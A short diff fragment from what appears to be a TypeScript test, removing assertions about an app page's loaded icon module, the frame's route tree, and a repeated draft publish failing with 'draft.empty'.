-    const subject = { kind: "app", id: app } as const;
-
-    const frame = await loadFrame(await builder.api.pages.open(app));
-    const { revision } = await builder.api.drafts.get(subject);
-
-    expect({
-      // Its icon's file, served from where core kept it as the page
-      // opened, and no icons module of this release's.
-      icon: frame?.modules["lucide-react~icons~inbox.js"],
-      icons: Object.hasOwn(frame?.modules ?? {}, appModuleName(pageIcons.path)),
-      // Every module it loads links, the icon's too.
-      page: frame === null ? null : await evaluateFrame(frame),
-      again: await failure(
-        async () => await builder.api.drafts.publish(subject, revision)
-      ),
-    }).toStrictEqual({
-      icon: iconFile,
-      icons: false,
-      page: { routeTree: "object" },
-      again: "draft.empty",
     });
   });
 
